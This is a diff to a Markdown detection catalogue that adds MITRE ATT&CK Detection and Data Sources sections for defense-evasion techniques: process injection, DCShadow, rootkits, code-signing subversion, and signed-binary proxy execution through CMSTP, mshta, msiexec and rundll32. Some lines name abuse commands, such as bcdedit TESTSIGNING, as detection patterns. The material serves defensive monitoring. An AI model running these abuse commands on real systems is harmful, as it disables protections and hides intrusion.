+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code> and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Access
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3551,6 +5816,19 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> File system monitoring can determine if /proc files are being modified. Users should not have permission to modify these in most cases. 
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3585,6 +5863,22 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor and analyze calls to <code>CreateTransaction</code>, <code>CreateFileTransacted</code>, <code>RollbackTransaction</code>, and other rarely used functions indicative of TxF activity. Process Doppelgänging also invokes an outdated and undocumented implementation of the Windows process loader via calls to <code>NtCreateProcessEx</code> and <code>NtCreateThreadEx</code> as well as API calls used to modify memory within another process, such as <code>WriteProcessMemory</code>. (Citation: BlackHat Process Doppelgänging Dec 2017) (Citation: hasherezade Process Doppelgänging Dec 2017)
+>> 
+>> Scan file objects reported during the PsSetCreateProcessNotifyRoutine, (Citation: Microsoft PsSetCreateProcessNotifyRoutine routine) which triggers a callback whenever a process is created or deleted, specifically looking for file objects with enabled write access. (Citation: BlackHat Process Doppelgänging Dec 2017) Also consider comparing file objects loaded in memory to the corresponding file on disk. (Citation: hasherezade Process Doppelgänging Dec 2017)
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3608,6 +5902,24 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code>, <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
+>> 
+>> Processing hollowing commonly involves spawning an otherwise benign victim process. Consider correlating detections of processes created in a suspended state (ex: through API flags or process’ thread metadata) with other malicious activity such as attempts to modify a process' memory, especially by its parent process, or other abnormal process behavior.(Citation: Nviso Spoof Command Line 2020)(Citation: Mandiant Endpoint Evading 2019)
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Access
+>>-  Process: Process Creation
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3633,6 +5945,21 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitoring for Linux specific calls such as the ptrace system call should not generate large amounts of data due to their specialized nature, and can be a very effective method to detect some of the common process injection methods.(Citation: ArtOfMemoryForensics)  (Citation: GNU Acct)  (Citation: RHEL auditd)  (Citation: Chokepoint preload rootkits) 
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Access
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3658,6 +5985,21 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code>, <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Access
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3681,6 +6023,21 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code>, <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Access
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3704,6 +6061,20 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for malicious usage of system calls, such as ptrace and mmap, that can be used to attach to, manipulate memory, then redirect a processes' execution path. Monitoring for Linux specific calls such as the ptrace system call should not generate large amounts of data due to their specialized nature, and can be a very effective method to detect some of the common process injection methods.(Citation: ArtOfMemoryForensics)(Citation: GNU Acct)(Citation: RHEL auditd)(Citation: Chokepoint preload rootkits) 
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Module: Module Load
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3729,6 +6100,23 @@ Reflective code injection is very similar to [Process Injection](https://attack.
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor for code artifacts associated with reflectively loading code, such as the abuse of .NET functions such as <code>Assembly.Load()</code> and [Native API](https://attack.mitre.org/techniques/T1106) functions such as <code>CreateThread()</code>, <code>memfd_create()</code>, <code>execve()</code>, and/or <code>execveat()</code>.(Citation: 00sec Droppers)(Citation: S1 Old Rat New Tricks)
+
+Monitor for artifacts of abnormal process execution. For example, a common signature related to reflective code loading on Windows is mechanisms related to the .NET Common Language Runtime (CLR) -- such as mscor.dll, mscoree.dll, and clr.dll -- loading into abnormal processes (such as notepad.exe). Similarly, AMSI / ETW traces can be used to identify signs of arbitrary code execution from within the memory of potentially compromised processes.(Citation: MDSec Detecting DOTNET)(Citation: Introducing Donut)
+
+Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Module: Module Load
+-  Process: OS API Execution
+-  Script: Script Execution
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -3752,6 +6140,26 @@ This technique may bypass system logging and security monitors such as security 
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor and analyze network traffic associated with data replication (such as calls to DrsAddEntry, DrsReplicaAdd, and especially GetNCChanges) between DCs as well as to/from non DC hosts. (Citation: GitHub DCSYNCMonitor) (Citation: DCShadow Blog) DC replication will naturally take place every 15 minutes but can be triggered by an adversary or by legitimate urgent changes (ex: passwords). Also consider monitoring and alerting on the replication of AD objects (Audit Detailed Directory Service Replication Events 4928 and 4929). (Citation: DCShadow Blog)
+
+Leverage AD directory synchronization (DirSync) to monitor changes to directory state using AD replication cookies. (Citation: Microsoft DirSync) (Citation: ADDSecurity DCShadow Feb 2018)
+
+Baseline and periodically analyze the Configuration partition of the AD schema and alert on creation of nTDSDSA objects. (Citation: DCShadow Blog)
+
+Investigate usage of Kerberos Service Principal Names (SPNs), especially those associated with services (beginning with “GC/”) by computers not present in the DC organizational unit (OU). The SPN associated with the Directory Replication Service (DRS) Remote Protocol interface (GUID E3514235–4B06–11D1-AB04–00C04FC2DCD2) can be set without logging. (Citation: ADDSecurity DCShadow Feb 2018) A rogue DC must authenticate as a service using these two SPNs for the replication process to successfully complete.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Active Directory: Active Directory Object Creation
+-  Active Directory: Active Directory Object Modification
+-  Network Traffic: Network Traffic Content
+-  User Account: User Account Authentication
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -3771,6 +6179,19 @@ Adversaries may use rootkits to hide the presence of programs, files, network co
 
 Rootkits or rootkit enabling functionality may reside at the user or kernel level in the operating system or lower, to include a hypervisor, Master Boot Record, or [System Firmware](https://attack.mitre.org/techniques/T1542/001). (Citation: Wikipedia Rootkit) Rootkits have been seen for Windows, Linux, and Mac OS X systems. (Citation: CrowdStrike Linux Rootkit) (Citation: BlackHat Mac OSX Rootkit)
 
+</details>
+
+<details><summary>Detection</summary>
+
+Some rootkit protections may be built into anti-virus or operating system software. There are dedicated rootkit detection tools that look for specific types of rootkit behavior. Monitor for the existence of unrecognized DLLs, devices, services, and changes to the MBR. (Citation: Wikipedia Rootkit)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Drive: Drive Modification
+-  File: File Modification
+-  Firmware: Firmware Modification
 </details>
 
 <details><summary>SPL</summary>
@@ -3794,6 +6215,27 @@ Adversaries may attempt to subvert these trust mechanisms. The method adversarie
 
 </details>
 
+<details><summary>Detection</summary>
+
+Collect and analyze signing certificate metadata on software that executes within the environment to look for unusual certificate characteristics and outliers. Periodically baseline registered SIPs and trust providers (Registry entries and files on disk), specifically looking for new, modified, or non-Microsoft entries. (Citation: SpectorOps Subverting Trust Sept 2017) A system's root certificates are unlikely to change frequently. Monitor new certificates installed on a system that could be due to malicious activity.(Citation: SpectorOps Code Signing Dec 2017)
+
+Analyze Autoruns data for oddities and anomalies, specifically malicious files attempting persistent execution by hiding within auto-starting locations. Autoruns will hide entries signed by Microsoft or Windows by default, so ensure "Hide Microsoft Entries" and "Hide Windows Entries" are both deselected.(Citation: SpectorOps Subverting Trust Sept 2017) 
+
+Monitor and investigate attempts to modify extended file attributes with utilities such as <code>xattr</code>. Built-in system utilities may generate high false positive alerts, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible. 
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  File: File Metadata
+-  File: File Modification
+-  Module: Module Load
+-  Process: Process Creation
+-  Windows Registry: Windows Registry Key Creation
+-  Windows Registry: Windows Registry Key Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -3815,6 +6257,17 @@ Adversaries may attempt to subvert these trust mechanisms. The method adversarie
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Collect and analyze signing certificate metadata on software that executes within the environment to look for unusual certificate characteristics and outliers.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3840,6 +6293,19 @@ Adversaries may attempt to subvert these trust mechanisms. The method adversarie
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor processes and command-line arguments for actions that could be taken to modify the code signing policy of a system, such as <code>bcdedit.exe -set TESTSIGNING ON</code>.(Citation: Microsoft TESTSIGNING Feb 2021) Consider monitoring for modifications made to Registry keys associated with code signing policies, such as <code>HKCU\Software\Policies\Microsoft\Windows NT\Driver Signing</code>. Modifications to the code signing policy of a system are likely to be rare.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3873,6 +6339,24 @@ Adversaries may attempt to subvert these trust mechanisms. The method adversarie
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> The removal of the <code>com.apple.quarantine</code> flag by a user instead of the operating system is a suspicious action and should be examined further. Monitor and investigate attempts to modify extended file attributes with utilities such as <code>xattr</code>. Built-in system utilities may generate high false positive alerts, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible. Monitor software update frameworks that strip the <code>com.apple.quarantine</code> flag when performing updates. 
+>> 
+>> Review <code>false</code> values under the <code>LSFileQuarantineEnabled</code> entry in an application's <code>Info.plist</code> file (required by every application). <code>false</code> under <code>LSFileQuarantineEnabled</code> indicates that an application does not use the quarantine flag. Unsandboxed applications with an unspecified <code>LSFileQuarantineEnabled</code> entry will default to not setting the quarantine flag. 
+>> 
+>> QuarantineEvents is a SQLite database containing a list of all files assigned the <code>com.apple.quarantine</code> attribute, located at <code>~/Library/Preferences/com.apple.LaunchServices.QuarantineEventsV2</code>. Each event contains the corresponding UUID, timestamp, application, Gatekeeper score, and decision if it was allowed.(Citation: TheEclecticLightCompany Quarantine and the flag)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  File: File Modification
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3900,6 +6384,31 @@ Adversaries may attempt to subvert these trust mechanisms. The method adversarie
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> A system's root certificates are unlikely to change frequently. Monitor new certificates installed on a system that could be due to malicious activity.(Citation: SpectorOps Code Signing Dec 2017) Check pre-installed certificates on new systems to ensure unnecessary or suspicious certificates are not present. Microsoft provides a list of trustworthy root certificates online and through authroot.stl.(Citation: SpectorOps Code Signing Dec 2017) The Sysinternals Sigcheck utility can also be used (<code>sigcheck[64].exe -tuv</code>) to dump the contents of the certificate store and list valid certificates not rooted to the Microsoft Certificate Trust List.(Citation: Microsoft Sigcheck May 2017)
+>> 
+>> Installed root certificates are located in the Registry under <code>HKLM\SOFTWARE\Microsoft\EnterpriseCertificates\Root\Certificates\</code> and <code>[HKLM or HKCU]\Software[\Policies\]\Microsoft\SystemCertificates\Root\Certificates\</code>. There are a subset of root certificates that are consistent across Windows systems and can be used for comparison:(Citation: Tripwire AppUNBlocker)
+>> 
+>> * 18F7C1FCC3090203FD5BAA2F861A754976C8DD25
+>> * 245C97DF7514E7CF2DF8BE72AE957B9E04741E85
+>> * 3B1EFD3A66EA28B16697394703A72CA340A05BD5
+>> * 7F88CD7223F3C813818C994614A89C99FA3B5247
+>> * 8F43288AD272F3103B6FB1428485EA3014C0BCFE
+>> * A43489159A520F0D93D032CCAF37E7FE20A8B419
+>> * BE36A4562FB2EE05DBB3D32323ADF445084ED656
+>> * CDD4EEAE6000AC7F40C3802C171E30148030C072
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Windows Registry: Windows Registry Key Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3921,6 +6430,18 @@ Adversaries may attempt to subvert these trust mechanisms. The method adversarie
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor compressed/archive and image files downloaded from the Internet as the contents may not be tagged with the MOTW. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities.(Citation: Disable automount for ISO)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3951,6 +6472,32 @@ Adversaries may attempt to subvert these trust mechanisms. The method adversarie
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Periodically baseline registered SIPs and trust providers (Registry entries and files on disk), specifically looking for new, modified, or non-Microsoft entries. (Citation: SpectorOps Subverting Trust Sept 2017)
+>> 
+>> Enable CryptoAPI v2 (CAPI) event logging (Citation: Entrust Enable CAPI2 Aug 2017) to monitor and analyze error events related to failed trust validation (Event ID 81, though this event can be subverted by hijacked trust provider components) as well as any other provided information events (ex: successful validations). Code Integrity event logging may also provide valuable indicators of malicious SIP or trust provider loads, since protected processes that attempt to load a maliciously-crafted trust validation component will likely fail (Event ID 3033). (Citation: SpectorOps Subverting Trust Sept 2017)
+>> 
+>> Utilize Sysmon detection rules and/or enable the Registry (Global Object Access Auditing) (Citation: Microsoft Registry Auditing Aug 2016) setting in the Advanced Security Audit policy to apply a global system access control list (SACL) and event auditing on modifications to Registry values (sub)keys related to SIPs and trust providers: (Citation: Microsoft Audit Registry July 2012)
+>> 
+>> * HKLM\SOFTWARE\Microsoft\Cryptography\OID
+>> * HKLM\SOFTWARE\WOW6432Node\Microsoft\Cryptography\OID
+>> * HKLM\SOFTWARE\Microsoft\Cryptography\Providers\Trust
+>> * HKLM\SOFTWARE\WOW6432Node\Microsoft\Cryptography\Providers\Trust
+>> 
+>> **Note:** As part of this technique, adversaries may attempt to manually edit these Registry keys (ex: Regedit) or utilize the legitimate registration process using [Regsvr32](https://attack.mitre.org/techniques/T1218/010). (Citation: SpectorOps Subverting Trust Sept 2017)
+>> 
+>> Analyze Autoruns data for oddities and anomalies, specifically malicious files attempting persistent execution by hiding within auto-starting locations. Autoruns will hide entries signed by Microsoft or Windows by default, so ensure “Hide Microsoft Entries” and “Hide Windows Entries” are both deselected. (Citation: SpectorOps Subverting Trust Sept 2017)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>>-  Module: Module Load
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3974,6 +6521,25 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor processes and command-line parameters for signed binaries that may be used to proxy execution of malicious files. Compare recent invocations of signed binaries that may be used to proxy execution with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity. Legitimate programs used in suspicious ways, like msiexec.exe downloading an MSI file from the Internet, may be indicative of an intrusion. Correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
+
+Monitor for file activity (creations, downloads, modifications, etc.), especially for file types that are not typical within an environment and may be indicative of adversary activity.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  File: File Creation
+-  Module: Module Load
+-  Network Traffic: Network Connection Creation
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Windows Registry: Windows Registry Key Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -3995,6 +6561,24 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to detect and analyze the execution and arguments of CMSTP.exe. Compare recent invocations of CMSTP.exe with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity.
+>> 
+>> Sysmon events can also be used to identify potential abuses of CMSTP.exe. Detection strategy may depend on the specific adversary procedure, but potential rules include: (Citation: Endurant CMSTP July 2018)
+>> 
+>> * To detect loading and execution of local/remote payloads - Event 1 (Process creation) where ParentImage contains CMSTP.exe and/or Event 3 (Network connection) where Image contains CMSTP.exe and DestinationIP is external.
+>> * To detect [Bypass User Account Control](https://attack.mitre.org/techniques/T1548/002) via an auto-elevated COM interface - Event 10 (ProcessAccess) where CallTrace contains CMLUA.dll and/or Event 12 or 13 (RegistryEvent) where TargetObject contains CMMGR32.exe. Also monitor for events, such as the creation of processes (Sysmon Event 1), that involve auto-elevated CMSTP COM interfaces such as CMSTPLUA (3E5FC7F9-9A51-4367-9063-A120244FBEC7) and CMLUAUTIL (3E000D72-A845-4CD9-BD83-80C07C3B881F).
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Network Traffic: Network Connection Creation
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4016,6 +6600,21 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor and analyze the execution and arguments of hh.exe. (Citation: MsitPros CHM Aug 2017) Compare recent invocations of hh.exe with prior history of known good arguments to determine anomalous and potentially adversarial activity (ex: obfuscated and/or malicious commands). Non-standard process execution trees may also indicate suspicious or malicious behavior, such as if hh.exe is the parent process for suspicious processes and activity relating to other adversarial techniques.
+>> 
+>> Monitor presence and use of CHM files, especially if they are not typically used within an environment.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4041,6 +6640,30 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor and analyze activity related to items associated with CPL files, such as the control.exe and the <code>Control_RunDLL</code> and <code>ControlRunDLLAsUser</code> API functions in shell32.dll. When executed from the command line or clicked, control.exe will execute the CPL file (ex: <code>control.exe file.cpl</code>) before [Rundll32](https://attack.mitre.org/techniques/T1218/011) is used to call the CPL's API functions (ex: <code>rundll32.exe shell32.dll,Control_RunDLL file.cpl</code>). CPL files can be executed directly via the CPL API function with just the latter [Rundll32](https://attack.mitre.org/techniques/T1218/011) command, which may bypass detections and/or execution filters for control.exe.(Citation: TrendMicro CPL Malware Jan 2014)
+>> 
+>> Inventory Control Panel items to locate unregistered and potentially malicious files present on systems:
+>> 
+>> * Executable format registered Control Panel items will have a globally unique identifier (GUID) and registration Registry entries in <code>HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\ControlPanel\NameSpace</code> and <code>HKEY_CLASSES_ROOT\CLSID\{GUID}</code>. These entries may contain information about the Control Panel item such as its display name, path to the local file, and the command executed when opened in the Control Panel. (Citation: Microsoft Implementing CPL)
+>> * CPL format registered Control Panel items stored in the System32 directory are automatically shown in the Control Panel. Other Control Panel items will have registration entries in the <code>CPLs</code> and <code>Extended Properties</code> Registry keys of <code>HKEY_LOCAL_MACHINE or HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Control Panel</code>. These entries may include information such as a GUID, path to the local file, and a canonical name used to launch the file programmatically (<code> WinExec("c:\windows\system32\control.exe {Canonical_Name}", SW_NORMAL);</code>) or from a command line (<code>control.exe /name {Canonical_Name}</code>).(Citation: Microsoft Implementing CPL)
+>> * Some Control Panel items are extensible via Shell extensions registered in <code>HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Controls Folder\{name}\Shellex\PropertySheetHandlers</code> where {name} is the predefined name of the system item.(Citation: Microsoft Implementing CPL)
+>> 
+>> Analyze new Control Panel items as well as those present on disk for malicious content. Both executable and CPL formats are compliant Portable Executable (PE) images and can be examined using traditional tools and methods, pending anti-reverse-engineering techniques.(Citation: TrendMicro CPL Malware Jan 2014)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  Module: Module Load
+>>-  Process: OS API Execution
+>>-  Process: Process Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4064,6 +6687,18 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4085,6 +6720,18 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of InstallUtil.exe. Compare recent invocations of InstallUtil.exe with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. Command arguments used before and after the InstallUtil.exe invocation may also be useful in determining the origin and purpose of the binary being executed.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4110,6 +6757,21 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor processes and command-line parameters for suspicious or malicious use of MMC. Since MMC is a signed Windows binary, verify use of MMC is legitimate and not malicious. 
+>> 
+>> Monitor for creation and use of .msc files. MMC may legitimately be used to call Microsoft-created .msc files, such as <code>services.msc</code> or <code>eventvwr.msc</code>. Invoking non-Microsoft .msc files may be an indicator of malicious activity. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4133,6 +6795,20 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor the execution and arguments of mavinject.exe. Compare recent invocations of mavinject.exe with prior history of known good arguments and injected DLLs to determine anomalous and potentially adversarial activity.
+>> 
+>> Adversaries may rename abusable binaries to evade detections, but the argument <code>INJECTRUNNING</code> is required for mavinject.exe to perform [Dynamic-link Library Injection](https://attack.mitre.org/techniques/T1055/001) and may therefore be monitored to alert malicious activity.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4160,6 +6836,22 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of mshta.exe. Look for mshta.exe executing raw or obfuscated script within the command-line. Compare recent invocations of mshta.exe with prior history of known good arguments and executed .hta files to determine anomalous and potentially adversarial activity. Command arguments used before and after the mshta.exe invocation may also be useful in determining the origin and purpose of the .hta file being executed.
+>> 
+>> Monitor use of HTA files. If they are not typically used within an environment then execution of them may be suspicious
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  Network Traffic: Network Connection Creation
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4181,6 +6873,20 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of msiexec.exe. Compare recent invocations of msiexec.exe with prior history of known good arguments and executed MSI files or DLLs to determine anomalous and potentially adversarial activity. Command arguments used before and after the invocation of msiexec.exe may also be useful in determining the origin and purpose of the MSI files or DLLs being executed.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Module: Module Load
+>>-  Network Traffic: Network Connection Creation
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4202,6 +6908,19 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of odbcconf.exe. Compare recent invocations of odbcconf.exe with prior history of known good arguments and loaded DLLs to determine anomalous and potentially adversarial activity. Command arguments used before and after the invocation of odbcconf.exe may also be useful in determining the origin and purpose of the DLL being loaded.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4223,6 +6942,18 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
